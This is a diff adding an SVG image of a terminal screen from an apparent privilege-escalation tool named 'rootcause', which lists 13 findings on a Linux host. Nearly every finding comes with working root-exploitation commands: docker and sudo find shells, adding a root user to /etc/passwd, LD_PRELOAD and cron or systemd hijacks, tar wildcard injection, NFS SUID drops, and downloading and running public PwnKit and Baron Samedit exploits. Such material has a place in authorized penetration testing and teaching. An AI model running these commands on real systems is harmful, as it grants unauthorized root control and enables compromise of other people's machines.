@@ -1,0 +1,135 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1493" height="1770" font-family="monospace" font-size="14">
+<rect width="1493" height="1770" rx="8" fill="#1e2127"/>
+<rect width="1493" height="34" rx="8" fill="#2c313a"/>
+<rect y="26" width="1493" height="8" fill="#2c313a"/>
+<circle cx="18" cy="17" r="6" fill="#ff5f56"/>
+<circle cx="38" cy="17" r="6" fill="#ffbd2e"/>
+<circle cx="58" cy="17" r="6" fill="#27c93f"/>
+<text x="746" y="22" fill="#9da5b4" text-anchor="middle">rootcause</text>
+<text x="16.0" y="50" fill="#ffffff" font-weight="bold" xml:space="preserve">rootcause: 13 findings</text>
+<text x="200.8" y="50" fill="#d4d4d4" xml:space="preserve">   (3 critical  10 high)</text>
+<text x="16.0" y="90" fill="#d4d4d4" xml:space="preserve">1. </text>
+<text x="41.2" y="90" fill="#ff5f5f" font-weight="bold" xml:space="preserve">[CRITICAL]</text>
+<text x="125.2" y="90" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="133.6" y="90" fill="#ffffff" font-weight="bold" xml:space="preserve">You are in the docker group -&gt; root</text>
+<text x="427.6" y="90" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="110" fill="#d4d4d4" xml:space="preserve">   The docker group is root-equivalent; mount the host filesystem into a container.</text>
+<text x="16.0" y="130" fill="#d4d4d4" xml:space="preserve">      $ docker run -v /:/mnt --rm -it alpine chroot /mnt sh</text>
+<text x="16.0" y="150" fill="#d4d4d4" xml:space="preserve">   see https://gtfobins.github.io/gtfobins/docker/</text>
+<text x="16.0" y="190" fill="#d4d4d4" xml:space="preserve">2. </text>
+<text x="41.2" y="190" fill="#ff5f5f" font-weight="bold" xml:space="preserve">[CRITICAL]</text>
+<text x="125.2" y="190" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="133.6" y="190" fill="#ffffff" font-weight="bold" xml:space="preserve">sudo find -&gt; root shell (GTFOBins)</text>
+<text x="419.2" y="190" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="210" fill="#d4d4d4" xml:space="preserve">   You may run /usr/bin/find via sudo; find can spawn a root shell.</text>
+<text x="16.0" y="230" fill="#d4d4d4" xml:space="preserve">   ! The sudo rule shown is `/usr/bin/find` — keep its path/args.</text>
+<text x="16.0" y="250" fill="#d4d4d4" xml:space="preserve">      $ sudo /usr/bin/find . -exec /bin/sh \; -quit</text>
+<text x="16.0" y="270" fill="#d4d4d4" xml:space="preserve">   see https://gtfobins.github.io/gtfobins/find/</text>
+<text x="16.0" y="310" fill="#d4d4d4" xml:space="preserve">3. </text>
+<text x="41.2" y="310" fill="#ff5f5f" font-weight="bold" xml:space="preserve">[CRITICAL]</text>
+<text x="125.2" y="310" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="133.6" y="310" fill="#ffffff" font-weight="bold" xml:space="preserve">/etc/passwd is writable -&gt; instant root</text>
+<text x="461.2" y="310" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="330" fill="#d4d4d4" xml:space="preserve">   You can edit /etc/passwd, so add a root user with a password you know.</text>
+<text x="16.0" y="350" fill="#d4d4d4" xml:space="preserve">      $ openssl passwd -1 -salt x pass123   # -&gt; copy the hash below</text>
+<text x="16.0" y="370" fill="#d4d4d4" xml:space="preserve">      $ echo &#x27;r00t:$1$x$HASH:0:0:root:/root:/bin/bash&#x27; &gt;&gt; /etc/passwd</text>
+<text x="16.0" y="390" fill="#d4d4d4" xml:space="preserve">      $ su r00t   # password: pass123</text>
+<text x="16.0" y="430" fill="#d4d4d4" xml:space="preserve">4. </text>
+<text x="41.2" y="430" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="430" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="430" fill="#ffffff" font-weight="bold" xml:space="preserve">cap_setuid on python3.11 -&gt; root shell</text>
+<text x="419.2" y="430" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="450" fill="#d4d4d4" xml:space="preserve">   /usr/bin/python3.11 carries cap_setuid, so it can set uid 0 and drop you into a root shell.</text>
+<text x="16.0" y="470" fill="#d4d4d4" xml:space="preserve">      $ /usr/bin/python3.11 -c &#x27;import os; os.setuid(0); os.system(&quot;/bin/sh&quot;)&#x27;</text>
+<text x="16.0" y="490" fill="#d4d4d4" xml:space="preserve">   see https://gtfobins.github.io/gtfobins/python3/</text>
+<text x="16.0" y="530" fill="#d4d4d4" xml:space="preserve">5. </text>
+<text x="41.2" y="530" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="530" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="530" fill="#ffffff" font-weight="bold" xml:space="preserve">root cron runs writable script /opt/scripts/cleanup.sh</text>
+<text x="553.6" y="530" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="550" fill="#d4d4d4" xml:space="preserve">   A root cron job executes /opt/scripts/cleanup.sh, which you can modify; it runs as root on the next tick.</text>
+<text x="16.0" y="570" fill="#d4d4d4" xml:space="preserve">      $ echo &#x27;cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash&#x27; &gt;&gt; /opt/scripts/cleanup.sh</text>
+<text x="16.0" y="590" fill="#d4d4d4" xml:space="preserve">      $ # wait for the cron tick, then:</text>
+<text x="16.0" y="610" fill="#d4d4d4" xml:space="preserve">      $ /tmp/rootbash -p</text>
+<text x="16.0" y="650" fill="#d4d4d4" xml:space="preserve">6. </text>
+<text x="41.2" y="650" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="650" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="650" fill="#ffffff" font-weight="bold" xml:space="preserve">sudo preserves LD_PRELOAD -&gt; root shell</text>
+<text x="427.6" y="650" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="670" fill="#d4d4d4" xml:space="preserve">   env_keep lets LD_PRELOAD survive into a sudo&#x27;d program; load your own library as root.</text>
+<text x="16.0" y="690" fill="#d4d4d4" xml:space="preserve">      $ cat &gt; /tmp/x.c &lt;&lt;&#x27;EOF&#x27;</text>
+<text x="16.0" y="710" fill="#d4d4d4" xml:space="preserve">        #include &lt;stdlib.h&gt;</text>
+<text x="16.0" y="730" fill="#d4d4d4" xml:space="preserve">        #include &lt;unistd.h&gt;</text>
+<text x="16.0" y="750" fill="#d4d4d4" xml:space="preserve">        void _init(){setuid(0);system(&quot;/bin/sh&quot;);}</text>
+<text x="16.0" y="770" fill="#d4d4d4" xml:space="preserve">        EOF</text>
+<text x="16.0" y="790" fill="#d4d4d4" xml:space="preserve">      $ gcc -fPIC -shared -nostartfiles -o /tmp/x.so /tmp/x.c</text>
+<text x="16.0" y="810" fill="#d4d4d4" xml:space="preserve">      $ sudo LD_PRELOAD=/tmp/x.so &lt;any-allowed-command&gt;</text>
+<text x="16.0" y="830" fill="#d4d4d4" xml:space="preserve">   see https://www.hackingarticles.in/linux-privilege-escalation-using-ld_preload/</text>
+<text x="16.0" y="870" fill="#d4d4d4" xml:space="preserve">7. </text>
+<text x="41.2" y="870" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="870" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="870" fill="#ffffff" font-weight="bold" xml:space="preserve">SUID vim.basic -&gt; root shell (GTFOBins)</text>
+<text x="427.6" y="870" fill="#d4d4d4" xml:space="preserve">  (firm)</text>
+<text x="16.0" y="890" fill="#d4d4d4" xml:space="preserve">   /usr/bin/vim.basic has the SUID bit and runs as root; vim.basic can keep those privileges.</text>
+<text x="16.0" y="910" fill="#d4d4d4" xml:space="preserve">      $ /usr/bin/vim.basic -c &#x27;:py3 import os; os.setuid(0); os.execl(&quot;/bin/sh&quot;,&quot;sh&quot;,&quot;-c&quot;,&quot;reset; exec sh&quot;)&#x27;</text>
+<text x="16.0" y="930" fill="#d4d4d4" xml:space="preserve">   see https://gtfobins.github.io/gtfobins/vim/</text>
+<text x="16.0" y="970" fill="#d4d4d4" xml:space="preserve">8. </text>
+<text x="41.2" y="970" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="970" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="970" fill="#ffffff" font-weight="bold" xml:space="preserve">root cron uses tar with a wildcard -&gt; injection</text>
+<text x="494.8" y="970" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="990" fill="#d4d4d4" xml:space="preserve">   `*/5 * * * * root cd /opt/backups &amp;&amp; tar czf /var/backups/all.tgz *` expands `*` in a directory you may control; drop files named like tar options to run commands as root.</text>
+<text x="16.0" y="1010" fill="#d4d4d4" xml:space="preserve">      $ echo &#x27;cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash&#x27; &gt; shell.sh</text>
+<text x="16.0" y="1030" fill="#d4d4d4" xml:space="preserve">      $ touch -- &#x27;--checkpoint=1&#x27;</text>
+<text x="16.0" y="1050" fill="#d4d4d4" xml:space="preserve">      $ touch -- &#x27;--checkpoint-action=exec=sh shell.sh&#x27;</text>
+<text x="16.0" y="1070" fill="#d4d4d4" xml:space="preserve">      $ # next cron tick runs it as root, then: /tmp/rootbash -p</text>
+<text x="16.0" y="1090" fill="#d4d4d4" xml:space="preserve">   see https://www.hackingarticles.in/exploiting-wildcard-for-privilege-escalation/</text>
+<text x="16.0" y="1130" fill="#d4d4d4" xml:space="preserve">9. </text>
+<text x="41.2" y="1130" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="91.6" y="1130" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="100.0" y="1130" fill="#ffffff" font-weight="bold" xml:space="preserve">NFS export /srv/share has no_root_squash -&gt; root</text>
+<text x="503.2" y="1130" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="1150" fill="#d4d4d4" xml:space="preserve">   /srv/share trusts your remote root; mount it, drop a SUID root shell, run it on the box.</text>
+<text x="16.0" y="1170" fill="#d4d4d4" xml:space="preserve">      $ # on your machine (as root):</text>
+<text x="16.0" y="1190" fill="#d4d4d4" xml:space="preserve">      $ mount -o rw,vers=3 TARGET:/srv/share /mnt</text>
+<text x="16.0" y="1210" fill="#d4d4d4" xml:space="preserve">      $ cp /bin/bash /mnt/rootbash; chmod 4755 /mnt/rootbash</text>
+<text x="16.0" y="1230" fill="#d4d4d4" xml:space="preserve">      $ # on the target: /path/rootbash -p</text>
+<text x="16.0" y="1250" fill="#d4d4d4" xml:space="preserve">   see https://www.hackingarticles.in/linux-privilege-escalation-using-misconfigured-nfs/</text>
+<text x="16.0" y="1290" fill="#d4d4d4" xml:space="preserve">10. </text>
+<text x="49.6" y="1290" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1290" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1290" fill="#ffffff" font-weight="bold" xml:space="preserve">sudo 1.8.31 — likely Baron Samedit (CVE-2021-3156)</text>
+<text x="528.4" y="1290" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="1310" fill="#d4d4d4" xml:space="preserve">   sudo 1.8.31 is in the Baron Samedit range; a heap overflow via `sudoedit -s` gives root to any local user, no sudo rights needed.</text>
+<text x="16.0" y="1330" fill="#d4d4d4" xml:space="preserve">   ! Patched in 1.8.31p2 / 1.9.5p2 — confirm the exact patch level (the `pN` suffix).</text>
+<text x="16.0" y="1350" fill="#d4d4d4" xml:space="preserve">      $ # build the PoC on a matching target, e.g.:</text>
+<text x="16.0" y="1370" fill="#d4d4d4" xml:space="preserve">      $ git clone https://github.com/blasty/CVE-2021-3156 &amp;&amp; cd CVE-2021-3156 &amp;&amp; make &amp;&amp; ./sudo-hax-me-a-sandwich</text>
+<text x="16.0" y="1390" fill="#d4d4d4" xml:space="preserve">   see https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-heap-based-overflow-sudo.txt</text>
+<text x="16.0" y="1430" fill="#d4d4d4" xml:space="preserve">11. </text>
+<text x="49.6" y="1430" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1430" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1430" fill="#ffffff" font-weight="bold" xml:space="preserve">SUID pkexec — likely PwnKit (CVE-2021-4034)</text>
+<text x="469.6" y="1430" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="1450" fill="#d4d4d4" xml:space="preserve">   pkexec is SUID; unpatched versions give instant root via PwnKit.</text>
+<text x="16.0" y="1470" fill="#d4d4d4" xml:space="preserve">   ! Check the version is vulnerable (polkit &lt; 0.120 on most distros before Jan 2022).</text>
+<text x="16.0" y="1490" fill="#d4d4d4" xml:space="preserve">      $ # build &amp; run: https://github.com/ly4k/PwnKit</text>
+<text x="16.0" y="1510" fill="#d4d4d4" xml:space="preserve">      $ curl -L -o PwnKit https://github.com/ly4k/PwnKit/releases/latest/download/PwnKit; chmod +x PwnKit; ./PwnKit</text>
+<text x="16.0" y="1530" fill="#d4d4d4" xml:space="preserve">   see https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt</text>
+<text x="16.0" y="1570" fill="#d4d4d4" xml:space="preserve">12. </text>
+<text x="49.6" y="1570" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1570" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1570" fill="#ffffff" font-weight="bold" xml:space="preserve">writable systemd unit /etc/systemd/system/backup.service -&gt; root</text>
+<text x="646.0" y="1570" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="1590" fill="#d4d4d4" xml:space="preserve">   You can edit /etc/systemd/system/backup.service; point its ExecStart at your payload, then it runs as root when the unit (or its timer) next starts.</text>
+<text x="16.0" y="1610" fill="#d4d4d4" xml:space="preserve">      $ # set in /etc/systemd/system/backup.service:  ExecStart=/bin/bash -c &#x27;cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash&#x27;</text>
+<text x="16.0" y="1630" fill="#d4d4d4" xml:space="preserve">      $ sudo systemctl daemon-reload 2&gt;/dev/null; systemctl start $(basename /etc/systemd/system/backup.service) 2&gt;/dev/null</text>
+<text x="16.0" y="1650" fill="#d4d4d4" xml:space="preserve">      $ # or wait for its trigger, then: /tmp/rootbash -p</text>
+<text x="16.0" y="1690" fill="#d4d4d4" xml:space="preserve">13. </text>
+<text x="49.6" y="1690" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1690" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1690" fill="#ffffff" font-weight="bold" xml:space="preserve">Kernel may be vulnerable to Dirty Pipe (CVE-2022-0847)</text>
+<text x="562.0" y="1690" fill="#d4d4d4" xml:space="preserve">  (possible)</text>
+<text x="16.0" y="1710" fill="#d4d4d4" xml:space="preserve">   Kernel 5.11.0-37-generic is in the Dirty Pipe range; overwrite read-only files (e.g. /etc/passwd) as any user.</text>
+<text x="16.0" y="1730" fill="#d4d4d4" xml:space="preserve">   ! Patched in 5.16.11 / 5.15.25 / 5.10.102 — verify the exact point release.</text>
+<text x="16.0" y="1750" fill="#d4d4d4" xml:space="preserve">   see https://dirtypipe.cm4all.com/</text>
+</svg>
